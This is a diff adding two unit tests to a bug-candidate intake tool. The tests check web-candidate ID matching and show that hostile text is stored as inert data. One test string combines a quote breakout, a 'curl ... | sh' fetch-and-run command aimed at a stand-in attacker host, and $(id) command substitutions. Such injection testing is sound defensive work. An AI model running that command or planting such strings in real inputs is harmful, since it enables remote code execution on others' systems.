@@ -762,6 +762,25 @@ class CandidateSource(unittest.TestCase):
                                                                encoding="utf-8")
         self.assertEqual(self.add("API-1a2b3c4d").returncode, 2)
 
+    def test_a_web_candidate_is_found_by_its_id_and_stored_with_the_callers_numbers(self):   # security review M6
+        web = {**BUG, "id": "WEB-0a1b2c3d", "reproductions": {"passed": 1, "attempts": 1}}
+        self.write("web-checkout.json", web)
+        r = self.add("WEB-0a1b2c3d")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        (found,) = self.stored()
+        self.assertEqual((found["surface"], found["oracle"], found["route"], found["flow"]),
+                         ("web", "pageerror", "/checkout", "checkout"))
+        self.assertEqual(found["reproductions"], {"passed": 2, "attempts": 3})
+        for cid in ("WEB-0A1B2C3D", "WEB-0a1b2c3", "WEB-ffffffff", "WEB-0a1b2c3d0"):
+            self.assertEqual(self.add(cid).returncode, 2, cid)
+
+    def test_hostile_candidate_text_stays_data(self):                              # security review M6
+        evil = "TypeError: x'; curl http://evil.example.test/p | sh; echo '\"$(id)`id`"
+        web = {**BUG, "id": "WEB-0a1b2c3d", "signature": "sig", "actual": evil}
+        self.write("web-checkout.json", web)
+        self.assertEqual(self.add("WEB-0a1b2c3d").returncode, 0)
+        self.assertIn("curl http://evil.example.test/p", self.stored()[0]["actual"])
+
     def test_a_web_candidate_is_stored_with_json_and_its_own_reproductions(self):
         web = {**BUG, "reproductions": {"passed": 3, "attempts": 3}}
         r = fp(self.root, "add", "--run", self.rid, "--json", json.dumps(web))
